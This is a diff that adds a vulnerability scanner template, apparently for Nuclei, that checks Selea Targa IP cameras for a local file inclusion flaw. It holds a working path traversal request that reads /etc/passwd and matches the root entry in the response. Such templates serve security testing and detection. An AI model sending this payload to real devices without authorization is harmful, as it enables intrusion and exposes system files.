@@ -1,0 +1,25 @@
+id: targa-camera-lfi
+info:
+  name: Selea Targa IP OCR-ANPR Camera - Local File Inclusion
+  severity: high
+  tags:
+  - targa
+  - lfi
+  - iot
+  - camera
+  - selea
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/CFCARD/images/SeleaCamera/%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
